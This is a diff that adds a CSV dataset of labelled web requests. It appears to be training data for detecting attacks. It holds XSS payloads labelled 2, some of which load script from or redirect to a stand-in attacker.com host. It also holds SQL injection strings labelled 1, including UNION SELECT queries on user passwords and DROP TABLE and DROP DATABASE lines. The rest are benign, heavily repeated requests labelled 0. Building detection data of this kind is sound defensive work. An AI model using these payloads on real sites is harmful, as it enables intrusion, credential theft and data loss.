@@ -1,0 +1,633 @@
+request,label
+<script>alert('XSS')</script>,2
+<img src='x' onerror='alert(1)'>,2
+<body onload=alert('XSS')>,2
+<a href='javascript:alert(1)'>Click me</a>,2
+<input type='text' value='XSS' onfocus='alert(1)'>,2
+<iframe src='javascript:alert(1)'></iframe>,2
+<div onmouseover='alert(1)'>Hover me</div>,2
+<img src='x' onerror='alert(1)'>,2
+<script>fetch('http://attacker.com')</script>,2
+<script>alert('XSS')</script>,2
+<input type='text' onfocus='alert(1)'>,2
+<a href='javascript:alert(1)'>Click</a>,2
+<img src='1' onerror='alert(1)'>,2
+<iframe src='http://attacker.com'></iframe>,2
+<div onmouseover='alert(1)'>Hover over me</div>,2
+<body onload=alert(1)>,2
+<script>alert('Hacked')</script>,2
+<a href='javascript:confirm(1)'>Click me</a>,2
+<script src='http://attacker.com'></script>,2
+<img src='http://attacker.com' onerror='alert(1)'>,2
+<div onmouseover='alert(1)'>Hover</div>,2
+<script>eval('alert(1)')</script>,2
+<form action='http://attacker.com'></form>,2
+<iframe src='http://attacker.com'></iframe>,2
+<div onclick='alert(1)'>Click me</div>,2
+<a href='#' onclick='alert(1)'>Click</a>,2
+<img src='http://attacker.com' onerror='alert(1)'>,2
+<script>document.write('XSS')</script>,2
+<script>alert('XSS Attack')</script>,2
+<img src='javascript:alert(1)'>,2
+<input type='text' value='XSS' onfocus='alert(1)'>,2
+<form action='javascript:alert(1)'>Submit</form>,2
+<script>alert('Hacked')</script>,2
+<input type='text' onfocus='alert(1)'>,2
+<script>alert('XSS!')</script>,2
+<div onmouseover='alert(1)'>Hover me</div>,2
+<script>alert('Injected')</script>,2
+<iframe src='http://attacker.com'></iframe>,2
+<form action='http://attacker.com'></form>,2
+<script>eval('alert(1)')</script>,2
+<img src='http://attacker.com' onerror='alert(1)'>,2
+<body onload='alert(1)'>,2
+<input type='text' value='XSS' onfocus='alert(1)'>,2
+<a href='javascript:alert(1)'>Click here</a>,2
+<script>alert('XSS attack')</script>,2
+<form action='javascript:alert(1)'></form>,2
+<script>document.location='http://attacker.com'</script>,2
+<script>alert('Malicious')</script>,2
+<a href='javascript:eval(atk)'>Click</a>,2
+<iframe src='javascript:alert(1)'></iframe>,2
+<script>alert('XSS')</script>,2
+<div onmouseover='alert(1)'>Hover over me</div>,2
+<img src='1' onerror='alert(1)'>,2
+<script>alert(1)</script>,2
+<body onload='alert(1)'>,2
+<a href='#' onclick='alert(1)'>Click here</a>,2
+<img src='http://attacker.com' onerror='alert(1)'>,2
+<script>alert('XSS attack!')</script>,2
+<input type='text' onfocus='alert(1)'>,2
+<script>alert('XSS')</script>,2
+<a href='javascript:alert(1)'>Click me</a>,2
+<script>alert('Test XSS')</script>,2
+<img src='http://attacker.com' onerror='alert(1)'>,2
+<body onload='alert(1)'>,2
+<input type='text' value='XSS' onfocus='alert(1)'>,2
+<script>alert('XSS!')</script>,2
+<form action='http://attacker.com'></form>,2
+<a href='javascript:alert(1)'>Click</a>,2
+<script>alert('Injected')</script>,2
+<img src='http://attacker.com' onerror='alert(1)'>,2
+<iframe src='http://attacker.com'></iframe>,2
+<script>document.write('Hacked')</script>,2
+<body onload='alert(1)'>,2
+<form action='javascript:alert(1)'>Submit</form>,2
+<a href='javascript:alert(1)'>Click</a>,2
+<script>alert('Alert')</script>,2
+<div onclick='alert(1)'>Click</div>,2
+<a href='javascript:confirm(1)'>Click here</a>,2
+<script>eval('alert(1)')</script>,2
+<script>alert('Hack!')</script>,2
+<img src='http://attacker.com' onerror='alert(1)'>,2
+<div onmouseover='alert(1)'>Hover over me</div>,2
+<iframe src='http://attacker.com'></iframe>,2
+<script>alert('XSS')</script>,2
+<input type='text' value='XSS' onfocus='alert(1)'>,2
+<a href='javascript:alert(1)'>Click here</a>,2
+<script>document.write('Injected')</script>,2
+SELECT * FROM users WHERE username = '' OR 1=1 --,1
+SELECT * FROM users WHERE username = 'admin' --,1
+SELECT * FROM products WHERE id = 1 UNION SELECT null, null, username, password FROM users --,1
+SELECT * FROM users WHERE email = '' OR 1=1 --,1
+DROP TABLE users --,1
+SELECT username, password FROM users WHERE username = 'admin' --,1
+' OR 'a' = 'a,1
+' OR 1=1 --,1
+admin' --,1
+SELECT * FROM orders WHERE id = 1 UNION SELECT null, null, username, password FROM users --,1
+SELECT * FROM users WHERE id = 1 OR 1=1 --,1
+SELECT * FROM users WHERE id = '1' UNION SELECT username, password FROM users --,1
+SELECT * FROM employees WHERE id = '' UNION SELECT username, password FROM users --,1
+SELECT * FROM users WHERE username = 'admin' AND password = '' OR 1=1 --,1
+' OR 1=1 --,1
+' AND 1=1 --,1
+SELECT * FROM users WHERE id = 1 OR 1=1 --,1
+SELECT * FROM users WHERE id = '' UNION SELECT username, password FROM users --,1
+SELECT * FROM products WHERE id = 1 UNION SELECT username, password FROM users --,1
+SELECT * FROM users WHERE username = 'admin' --,1
+SELECT * FROM users WHERE username = '' OR '1' = '1' --,1
+' AND 'a' = 'a',1
+1 OR 1=1,1
+SELECT password FROM users WHERE username = 'admin' --,1
+' OR '1' = '1' --,1
+SELECT * FROM orders WHERE id = 1 UNION SELECT username, password FROM users --,1
+SELECT * FROM customers WHERE id = '' OR 1=1 --,1
+DROP DATABASE test --,1
+SELECT * FROM orders WHERE order_id = '1' OR 1=1 --,1
+SELECT * FROM users WHERE username = 'admin' --,1
+SELECT * FROM users WHERE id = 1 UNION SELECT username, password FROM users --,1
+SELECT * FROM products WHERE id = 1 UNION SELECT username, password FROM users --,1
+SELECT * FROM users WHERE username = '' OR 1=1 --,1
+' OR 'a' = 'a',1
+SELECT * FROM orders WHERE order_id = '1' UNION SELECT null, null, username, password FROM users --,1
+SELECT * FROM users WHERE username = '' UNION SELECT username, password FROM users --,1
+SELECT * FROM users WHERE id = 1 OR 1=1 --,1
+SELECT * FROM orders WHERE order_id = '1' UNION SELECT username, password FROM users --,1
+SELECT * FROM users WHERE username = 'admin' --,1
+SELECT * FROM orders WHERE id = 1 UNION SELECT null, null, username, password FROM users --,1
+SELECT * FROM users WHERE email = '' UNION SELECT username, password FROM users --,1
+SELECT * FROM customers WHERE id = 1 UNION SELECT username, password FROM users --,1
+' OR '1' = '1' --,1
+SELECT * FROM orders WHERE id = 1 UNION SELECT username, password FROM users --,1
+' AND 1=1 --,1
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
+GET /home,0
+POST /login?username=user&password=pass,0
+GET /profile?id=123,0
+POST /submit?data=valid,0
+GET /dashboard,0
+POST /checkout?item=book&quantity=1,0
+GET /about,0
+POST /feedback?message=good,0
+GET /search?q=query,0
+POST /update?id=1&status=active,0
+GET /products?category=books,0
+POST /order?item=phone&quantity=2,0
+GET /contact,0
+POST /register?username=user&email=test@example.com,0
+GET /services,0
+POST /cart?action=add&id=123,0
+GET /faq,0
+POST /reset-password?email=user@example.com,0
+GET /terms,0
+POST /subscribe?email=user@example.com,0
+GET /privacy-policy,0
+POST /update-profile?name=user&address=123,0
+GET /blog,0
+POST /upload?file=testfile.txt,0
+GET /news,0
+POST /subscribe?plan=premium,0
+GET /events,0
+POST /checkout?item=laptop&quantity=1,0
+GET /test,0
+POST /purchase?item=shoes&quantity=2,0
+GET /catalog,0
+POST /add-to-cart?id=456,0
+GET /categories,0
+POST /review?product=123&rating=5,0
+GET /team,0
+POST /delete-account?username=user,0
+GET /dashboard?user=user,0
+POST /send-message?receiver=user&message=hello,0
+GET /orders,0
+POST /cancel-order?id=789,0
+GET /feedback,0
+POST /update-order?id=123&status=shipped,0
+GET /pricing,0
+POST /track-shipment?id=12345,0
+GET /home?section=news,0
+POST /send-feedback?rating=good,0
+GET /checkout?item=tablet&quantity=1,0
+POST /make-payment?amount=100,0
+GET /cart,0
+POST /update-cart?item=book&quantity=3,0
